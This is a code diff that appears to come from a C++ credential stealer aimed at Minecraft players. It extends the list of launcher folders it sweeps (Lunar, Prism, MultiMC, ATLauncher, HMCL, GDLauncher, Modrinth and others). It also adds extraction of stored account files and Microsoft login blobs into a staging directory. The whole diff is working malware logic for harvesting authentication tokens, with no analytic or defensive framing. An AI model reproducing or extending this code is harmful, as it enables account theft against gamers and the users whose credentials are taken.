@@ -502,11 +502,13 @@ void capture_badlion(const fs::path& stage) {
 void sweep_roots() {
     fs::path roots[] = {
         ROAM / ".dawn", LOCAL / ".dawn",                      // Dawn (ex-Feather)
-        ROAM / "ModrinthApp",                                 // Modrinth App
-        ROAM / "PrismLauncher", ROAM / "PolyMC",              // MultiMC family
-        ROAM / ".lunarclient",                                // Lunar extras
+        ROAM / "ModrinthApp", ROAM / "com.modrinth.theseus",  // Modrinth App
+        ROAM / "PrismLauncher", ROAM / "PolyMC", ROAM / "MultiMC", ROAM / "ATLauncher",  // MultiMC family
+        ROAM / ".lunarclient", HOME / ".lunarclient",         // Lunar extras
         ROAM / ".minecraft",                                  // TLauncher + vanilla extras
         ROAM / ".tlauncher",                                  // TLauncher starter data
+        ROAM / ".hmcl", HOME / ".hmcl",                        // HMCL
+        ROAM / "gdlauncher_carbon", ROAM / "gdlauncher_plus",  // GDLauncher generations
         ROAM / "LabyMod Launcher", ROAM / "LabyMod", LOCAL / "LabyMod",  // Laby
         ROAM / ".feather",                                    // pre-rename installs
     };
@@ -673,10 +675,18 @@ void collect_minecraft(const fs::path& stage) {
         extract_msa_blob(root.label + "-msa-json", root.dir / "launcher_msa_credentials.json", key);
         capture_vanilla_raw(stage, root.label, root.dir);
     }
-    extract_lunar("lunar", ROAM / ".lunarclient" / "settings" / "game" / "accounts.json");
-    extract_lunar("lunar-backup", ROAM / ".lunarclient" / "settings" / "game-backup" / "accounts.json");
+    // Lunar keeps its data directly under the user profile (%USERPROFILE%),
+    // not %APPDATA% - both are checked because forks and older builds differ.
+    for (const auto& base : {HOME, ROAM}) {
+        extract_lunar("lunar", base / ".lunarclient" / "settings" / "game" / "accounts.json");
+        extract_lunar("lunar-backup", base / ".lunarclient" / "settings" / "game-backup" / "accounts.json");
+    }
     extract_prism("prism", ROAM / "PrismLauncher" / "accounts.json");
     extract_prism("polymc", ROAM / "PolyMC" / "accounts.json");
+    extract_prism("multimc", ROAM / "MultiMC" / "accounts.json");
+    extract_prism("atlauncher", ROAM / "ATLauncher" / "accounts.json");
+    scan_json_file("hmcl", ROAM / ".hmcl" / "accounts.json");
+    scan_json_file("hmcl", HOME / ".hmcl" / "accounts.json");
     scan_json_file("tlauncher", ROAM / ".minecraft" / "TlauncherProfiles.json");
     scan_json_file("modrinth", ROAM / "ModrinthApp" / "caches" / "metadata" / "minecraft_auth.json");
     extract_modrinth_db(ROAM / "ModrinthApp" / "app.db");
